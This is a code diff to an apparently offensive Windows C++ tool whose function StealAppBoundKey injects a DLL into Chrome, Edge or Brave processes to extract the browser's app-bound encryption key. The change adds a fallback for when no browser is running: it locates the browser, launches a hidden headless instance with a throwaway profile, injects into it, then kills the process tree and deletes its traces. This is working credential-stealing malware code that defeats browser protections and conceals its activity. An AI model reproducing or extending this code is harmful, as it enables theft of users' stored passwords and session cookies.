@@ -11,6 +11,7 @@
 #include <cctype>
 #include <cstdio>
 #include <vector>
+#include <filesystem>
 
 #pragma comment(lib, "advapi32.lib")
 #pragma comment(lib, "psapi.lib")
@@ -248,6 +249,208 @@ static bool RemoteRun(HANDLE hp, const std::wstring& dllPath, HMODULE remoteBase
     return ok;
 }
 
+static bool FileExistsW(const std::wstring& p) {
+    DWORD a = GetFileAttributesW(p.c_str());
+    return (a != INVALID_FILE_ATTRIBUTES) && !(a & FILE_ATTRIBUTE_DIRECTORY);
+}
+
+static std::wstring TrimSpaceQ(const std::wstring& s) {
+    size_t a = 0;
+    while (a < s.size()
+           && (s[a] == L' ' || s[a] == L'\t' || s[a] == L'\r' || s[a] == L'\n'))
+        a++;
+    size_t b = s.size();
+    while (b > a
+           && (s[b - 1] == L' ' || s[b - 1] == L'\t' || s[b - 1] == L'\r'
+               || s[b - 1] == L'\n'))
+        b--;
+    std::wstring t = s.substr(a, b - a);
+    if (t.size() >= 2 && t.front() == L'"' && t.back() == L'"')
+        t = t.substr(1, t.size() - 2);
+    else if (!t.empty() && t.front() == L'"') {
+        size_t q = t.find(L'"', 1);
+        if (q != std::wstring::npos) t = t.substr(1, q - 1);
+    }
+    return t;
+}
+
+static std::wstring RegAppPath(const std::wstring& exe) {
+    std::wstring sub = L"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\" + exe;
+    HKEY roots[2] = {HKEY_LOCAL_MACHINE, HKEY_CURRENT_USER};
+    for (int i = 0; i < 2; i++) {
+        HKEY h = nullptr;
+        if (RegOpenKeyExW(roots[i], sub.c_str(), 0, KEY_READ, &h) != ERROR_SUCCESS)
+            continue;
+        wchar_t buf[1024];
+        DWORD cb = sizeof(buf);
+        DWORD tp = 0;
+        LONG rc = RegQueryValueExW(h, nullptr, nullptr, &tp, (LPBYTE)buf, &cb);
+        RegCloseKey(h);
+        if (rc != ERROR_SUCCESS) continue;
+        if (tp != REG_SZ && tp != REG_EXPAND_SZ) continue;
+        std::wstring v(buf, cb / 2);
+        size_t z = v.find(L'\0');
+        if (z != std::wstring::npos) v.resize(z);
+        if (tp == REG_EXPAND_SZ) {
+            wchar_t eb[2048];
+            DWORD n = ExpandEnvironmentStringsW(v.c_str(), eb, 2048);
+            if (n && n < 2048) v.assign(eb);
+        }
+        v = TrimSpaceQ(v);
+        if (!v.empty() && FileExistsW(v)) return v;
+    }
+    return L"";
+}
+
+static std::wstring ResolveBrowserExe(const std::wstring& proc) {
+    std::wstring hit = RegAppPath(proc);
+    if (!hit.empty()) return hit;
+    std::wstring rel;
+    if (_wcsicmp(proc.c_str(), L"chrome.exe") == 0)
+        rel = L"Google\\Chrome\\Application\\chrome.exe";
+    else if (_wcsicmp(proc.c_str(), L"msedge.exe") == 0)
+        rel = L"Microsoft\\Edge\\Application\\msedge.exe";
+    else if (_wcsicmp(proc.c_str(), L"brave.exe") == 0)
+        rel = L"BraveSoftware\\Brave-Browser\\Application\\brave.exe";
+    else
+        return L"";
+    const wchar_t* envs[3] = {L"ProgramFiles", L"ProgramFiles(x86)", L"LOCALAPPDATA"};
+    for (int i = 0; i < 3; i++) {
+        wchar_t b[MAX_PATH * 2];
+        DWORD n = GetEnvironmentVariableW(envs[i], b, MAX_PATH * 2);
+        if (!n || n >= MAX_PATH * 2) continue;
+        std::wstring c = std::wstring(b, n) + L"\\" + rel;
+        if (FileExistsW(c)) return c;
+    }
+    return L"";
+}
+
+static bool SpawnHeadless(const std::wstring& exe, DWORD& rootPid,
+                          std::wstring& profileDir) {
+    rootPid = 0;
+    profileDir.clear();
+    wchar_t tp[MAX_PATH];
+    if (!GetTempPathW(MAX_PATH, tp)) return false;
+    wchar_t nm[64];
+    swprintf_s(nm, L"sab_ud_%llu_%lu", GetTickCount64(), GetCurrentProcessId());
+    profileDir = std::wstring(tp) + nm;
+    CreateDirectoryW(profileDir.c_str(), nullptr);
+    std::wstring cmd = L"\"" + exe
+        + L"\" --headless=new --no-first-run --no-default-browser-check --disable-gpu"
+          L" --disable-extensions --disable-sync --no-service-autorun"
+          L" --disable-crash-reporter --disable-component-update --user-data-dir=\""
+        + profileDir + L"\" about:blank";
+    STARTUPINFOW si;
+    memset(&si, 0, sizeof(si));
+    si.cb = sizeof(si);
+    si.dwFlags = STARTF_USESHOWWINDOW;
+    si.wShowWindow = SW_HIDE;
+    PROCESS_INFORMATION pi;
+    memset(&pi, 0, sizeof(pi));
+    if (!CreateProcessW(exe.c_str(), cmd.data(), nullptr, nullptr, FALSE,
+                        CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi))
+        return false;
+    rootPid = pi.dwProcessId;
+    CloseHandle(pi.hThread);
+    CloseHandle(pi.hProcess);
+    return rootPid != 0;
+}
+
+static void HeadlessPids(DWORD root, const std::wstring& proc,
+                         std::vector<DWORD>& out) {
+    out.clear();
+    out.push_back(root);
+    HANDLE s = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (s == INVALID_HANDLE_VALUE) return;
+    struct E {
+        DWORD pid, ppid;
+        std::wstring exe;
+    };
+    std::vector<E> all;
+    PROCESSENTRY32W pe;
+    pe.dwSize = sizeof(pe);
+    if (Process32FirstW(s, &pe)) {
+        do {
+            all.push_back({pe.th32ProcessID, pe.th32ParentProcessID, pe.szExeFile});
+        } while (Process32NextW(s, &pe));
+    }
+    CloseHandle(s);
+    std::vector<DWORD> q;
+    q.push_back(root);
+    std::vector<DWORD> seen;
+    seen.push_back(root);
+    size_t qi = 0;
+    while (qi < q.size() && out.size() < 8) {
+        DWORD cur = q[qi++];
+        for (auto& e : all) {
+            if (e.ppid != cur) continue;
+            bool dup = false;
+            for (auto v : seen) {
+                if (v == e.pid) {
+                    dup = true;
+                    break;
+                }
+            }
+            if (dup) continue;
+            seen.push_back(e.pid);
+            q.push_back(e.pid);
+            if (seen.size() > 256) return;
+            if (_wcsicmp(e.exe.c_str(), proc.c_str()) == 0 && out.size() < 8)
+                out.push_back(e.pid);
+        }
+    }
+}
+
+static void KillTree(DWORD root) {
+    HANDLE s = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (s == INVALID_HANDLE_VALUE) return;
+    struct E {
+        DWORD pid, ppid;
+    };
+    std::vector<E> all;
+    PROCESSENTRY32W pe;
+    pe.dwSize = sizeof(pe);
+    if (Process32FirstW(s, &pe)) {
+        do {
+            all.push_back({pe.th32ProcessID, pe.th32ParentProcessID});
+        } while (Process32NextW(s, &pe));
+    }
+    CloseHandle(s);
+    std::vector<DWORD> q;
+    q.push_back(root);
+    std::vector<DWORD> seen;
+    seen.push_back(root);
+    std::vector<DWORD> order;
+    order.push_back(root);
+    size_t qi = 0;
+    while (qi < q.size()) {
+        DWORD cur = q[qi++];
+        for (auto& e : all) {
+            if (e.ppid != cur) continue;
+            bool dup = false;
+            for (auto v : seen) {
+                if (v == e.pid) {
+                    dup = true;
+                    break;
+                }
+            }
+            if (dup) continue;
+            seen.push_back(e.pid);
+            q.push_back(e.pid);
+            order.push_back(e.pid);
+            if (seen.size() > 256) break;
+        }
+        if (seen.size() > 256) break;
+    }
+    for (int i = (int)order.size() - 1; i >= 0; --i) {
+        HANDLE h = OpenProcess(PROCESS_TERMINATE, FALSE, order[i]);
+        if (h) {
+            TerminateProcess(h, 0);
+            CloseHandle(h);
+        }
+    }
+}
+
 std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::string& browserName) {
     std::vector<uint8_t> key;
     std::string ln = browserName;
@@ -399,9 +602,39 @@ std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::stri
         if (ok) scoped.push_back(p);
     }
     pids = scoped;
+    bool headless = false;
+    DWORD hlRoot = 0;
+    std::wstring hlProfile;
     if (pids.empty()) {
-        if (dllTemp) DeleteFileW(dll.c_str());
-        return key;
+        std::wstring exe = ResolveBrowserExe(proc);
+        if (exe.empty()) {
+            if (dllTemp) DeleteFileW(dll.c_str());
+            return key;
+        }
+        if (!SpawnHeadless(exe, hlRoot, hlProfile)) {
+            if (!hlProfile.empty()) {
+                std::error_code ec;
+                std::filesystem::remove_all(hlProfile, ec);
+            }
+            if (dllTemp) DeleteFileW(dll.c_str());
+            return key;
+        }
+        headless = true;
+        Sleep(2500);
+        std::vector<DWORD> hlPids;
+        HeadlessPids(hlRoot, proc, hlPids);
+        if (hlPids.empty()) {
+            KillTree(hlRoot);
+            {
+                std::error_code ec;
+                std::filesystem::remove_all(hlProfile, ec);
+            }
+            DeleteFileW(out.c_str());
+            DeleteFileW(mark.c_str());
+            if (dllTemp) DeleteFileW(dll.c_str());
+            return key;
+        }
+        pids = hlPids;
     }
     EnableDebug();
     std::wstring wapp = Utf8ToWide(appDir);
@@ -453,6 +686,14 @@ std::vector<uint8_t> StealAppBoundKey(const std::string& appDir, const std::stri
         }
         CloseHandle(hp);
         if (key.size() == 32) break;
+    }
+    if (headless) {
+        KillTree(hlRoot);
+        Sleep(500);
+        {
+            std::error_code ec;
+            std::filesystem::remove_all(hlProfile, ec);
+        }
     }
     DeleteFileW(out.c_str());
     DeleteFileW(mark.c_str());
